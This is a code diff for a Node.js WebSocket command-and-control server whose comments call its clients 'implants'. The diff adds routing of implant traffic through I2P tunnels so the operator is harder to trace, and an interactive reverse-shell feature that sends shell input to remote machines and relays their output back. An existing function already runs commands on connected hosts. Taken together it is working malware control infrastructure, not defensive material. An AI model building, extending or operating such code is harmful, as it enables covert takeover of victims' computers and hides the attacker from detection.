@@ -2,15 +2,17 @@
 
 import { createServer } from 'http';
 import { WebSocketServer } from 'ws';
-import { pushOutput } from '../ui/outputBus.js';
+import { pushOutput, pushShell } from '../ui/outputBus.js';
 import { log, warn, error } from '../utils/logger.js';
 
 import {
   PORT,
+  I2P,
   TIMEOUT_CHECK_INTERVAL_MS
 } from '../config.js';
 
 import * as db from './database.js';
+import { i2pGuide } from '../utils/i2p.js';
 
 /* =====================
    BOOTSTRAP
@@ -29,6 +31,16 @@ export function startServer() {
 
   server.listen(PORT, '0.0.0.0', () => {
      log(`Server running on ws://0.0.0.0:${PORT}`);
+
+     if (I2P.enabled) {
+       log('I2P mode enabled - expose this port through an I2P server tunnel');
+       for (const line of i2pGuide({
+         localPort: PORT,
+         i2pPort: I2P.serverTunnelPort || PORT
+       }).split('\n')) {
+         log(line);
+       }
+     }
   });
 
   return { server, wss };
@@ -72,6 +84,12 @@ ws.on('close', () => {
   if (registeredUuid) {
     clients.delete(registeredUuid);
     db.markOffline(registeredUuid);
+
+    if (shellSessions.has(registeredUuid)) {
+      pushShell(registeredUuid, { exit: true, code: 'disconnected', ts: Date.now() });
+      shellSessions.delete(registeredUuid);
+    }
+
     log(`[-] Offline: ${registeredUuid}`);
   } else {
     log(`[-] Connection closed (never registered) from ${ip}`);
@@ -97,13 +115,18 @@ function handleMessage(ws, data, ip, getUUID, setUUID) {
     if (msg.type === 'register') {
       const uuid = (msg.uuid || '').trim();
       const hostname = (msg.hostname || 'unknown').trim();
+      const transport = msg.transport === 'i2p' ? 'i2p' : 'direct';
+
+      // Implants over I2P are always seen coming from the local I2P router,
+      // so record the channel instead of a meaningless 127.0.0.1.
+      const channel = transport === 'i2p' ? 'i2p-tunnel' : ip;
 
       if (!uuid || uuid.length < 8) {
         ws.close(1008, 'Bad UUID');
         return;
       }
 
-      db.registerOrUpdateDevice({ uuid, hostname, ip });
+      db.registerOrUpdateDevice({ uuid, hostname, ip: channel });
 
       setUUID(uuid);
 clients.set(uuid, ws);
@@ -115,7 +138,7 @@ clients.set(uuid, ws);
         server_time: Math.floor(Date.now() / 1000)
       }));
 
-       log(`Online: ${uuid} (${hostname})`);
+       log(`Online: ${uuid} (${hostname}) via ${channel}`);
 
       return;
     }
@@ -124,8 +147,16 @@ clients.set(uuid, ws);
 
     if (msg.type === 'ping' && getUUID()) {
       if (msg.uuid === getUUID()) {
-        db.updateHeartbeat({ uuid: getUUID(), ip });
+        const channel = msg.transport === 'i2p' ? 'i2p-tunnel' : ip;
+        db.updateHeartbeat({ uuid: getUUID(), ip: channel });
       }
+      return;
+    }
+
+    /* INTERACTIVE SHELL */
+
+    if (msg.type === 'shell' && getUUID()) {
+      handleShellMessage(msg, getUUID());
       return;
     }
 
@@ -155,6 +186,69 @@ export function sendCommand(uuid, command, shell = 'cmd') {
   }));
 
   return true;
+}
+
+
+/* =====================
+   INTERACTIVE REVERSE SHELL
+===================== */
+
+export const shellSessions = new Map();
+
+export function openShell(uuid, shell = 'cmd') {
+  const ws = clients.get(uuid);
+
+  if (!ws || ws.readyState !== ws.OPEN) {
+    return false;
+  }
+
+  ws.send(JSON.stringify({ type: 'shell', action: 'open', shell }));
+  shellSessions.set(uuid, { open: true, shell, openedAt: Date.now() });
+
+  return true;
+}
+
+export function sendShellInput(uuid, data) {
+  const ws = clients.get(uuid);
+
+  if (!ws || ws.readyState !== ws.OPEN) {
+    return false;
+  }
+
+  ws.send(JSON.stringify({ type: 'shell', action: 'input', data: String(data) }));
+  return true;
+}
+
+export function closeShell(uuid) {
+  shellSessions.delete(uuid);
+
+  const ws = clients.get(uuid);
+  if (ws && ws.readyState === ws.OPEN) {
+    ws.send(JSON.stringify({ type: 'shell', action: 'close' }));
+  }
+}
+
+export function isShellOpen(uuid) {
+  return shellSessions.has(uuid);
+}
+
+function handleShellMessage(msg, uuid) {
+  const action = msg.action;
+
+  if (action === 'opened') {
+    pushShell(uuid, { opened: true, shell: msg.data || 'cmd', ts: msg.ts || Date.now() });
+  } else if (action === 'output') {
+    pushShell(uuid, {
+      channel: msg.channel === 'err' ? 'err' : 'out',
+      data: msg.data || '',
+      ts: msg.ts || Date.now()
+    });
+  } else if (action === 'exit') {
+    pushShell(uuid, { exit: true, code: msg.data, ts: msg.ts || Date.now() });
+    shellSessions.delete(uuid);
+  } else if (action === 'error') {
+    pushShell(uuid, { error: msg.data || 'shell error', ts: msg.ts || Date.now() });
+  }
 }
 
 
